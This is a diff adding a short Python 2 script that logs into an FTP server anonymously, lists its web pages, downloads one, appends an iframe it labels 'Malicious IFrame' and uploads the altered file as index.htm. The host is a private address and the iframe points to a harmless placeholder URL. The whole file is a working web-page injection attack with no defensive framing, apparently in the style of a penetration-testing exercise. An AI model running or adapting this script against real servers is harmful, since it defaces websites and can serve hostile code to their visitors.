@@ -1,0 +1,45 @@
+#!/usr/bin/env python2
+
+import ftplib
+import os
+
+def anonLogin(hostname):
+    try:
+        ftp = ftplib.FTP(hostname)
+        ftp.login('anonymous', '')
+        print '\n[*] ' + str(hostname) +\
+        ' FTP Anonymous Logon Succeeded.'
+        dirList = ftp.nlst()
+        for fn in dirList:
+            if '.htm' in fn or '.php' in fn or '.asp' in fn:
+                print '[+] Found default page: ' + fn
+        ftp.quit()
+        return True
+    except Exception, e:
+        print '\n[-] ' + str(hostname) +\
+        ' FTP Anonymous Logon Failed.'
+        return False
+
+def injectPage(ftp, page, redirect):
+    f = open(page + '.tmp', 'w')
+    ftp.cwd('www')
+    ftp.retrlines('RETR ' + page, f.write)
+    print '[+] Downloaded Page: ' + page
+    f.write(redirect)
+    f.close()
+    os.chmod(page + '.tmp', 0666)
+    print '[+] Injected Malicious IFrame on: ' + page
+    # FTP server won't let us overwrite, but will let us upload
+    ftp.storlines('STOR ' + 'index.htm', open(page + '.tmp'))
+    print '[+] Uploaded Injected Page: ' + page
+
+host = '192.168.0.2'
+page = 'index.html'
+redirect = '<iframe src="http://www.google.com"></iframe>'
+
+if anonLogin(host):
+    ftp = ftplib.FTP(host)
+    ftp.login('anonymous', '')
+    injectPage(ftp, page, redirect)
+else:
+    print("Could not login to ftp server")
